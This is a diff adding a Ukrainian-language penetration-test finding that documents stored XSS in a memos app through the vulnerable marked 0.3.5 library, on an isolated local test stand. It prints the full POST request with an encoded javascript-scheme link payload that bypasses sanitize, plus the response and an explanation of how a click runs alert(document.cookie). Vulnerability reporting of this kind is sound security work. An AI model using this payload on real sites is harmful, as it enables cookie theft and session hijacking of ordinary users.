@@ -1,0 +1,20 @@
+V-06. Збережений XSS у нотатках через вразливу бібліотеку marked 0.3.5 (POST /memos)
+Ціль: http://127.0.0.1:4000 (власний ізольований стенд)
+Час: 2026-12-10T15:08:14.351Z
+
+Запит:
+POST /memos HTTP/1.1
+Host: 127.0.0.1:4000
+Cookie: connect.sid=s%3AOg0mCg…
+Content-Type: application/x-www-form-urlencoded
+
+memo=%5B%D0%97%D0%B2%D1%96%D1%82+%D0%B7%D0%B0+%D0%BA%D0%B2%D0%B0%D1%80%D1%82%D0%B0%D0%BB%5D%28javascript%26%2358this%3Balert%28document.cookie%26%2341%3B%29
+
+Відповідь — посилання зі схемою javascript: пройшло sanitize:
+HTTP/1.1 200
+
+<a href="javascript&#58this;alert(document.cookie&#41;">Звіт за квартал</a>
+<a href="javascript&#58this;rgrV06b&#40;&#41;">rgr-b</a>
+<a href="javascript&#58this;rgrV06a(&#41;">rgr-a</a>
+
+Браузер декодує &#58 як «:», тому клік виконує alert(document.cookie) у кожного, хто відкрив /memos.
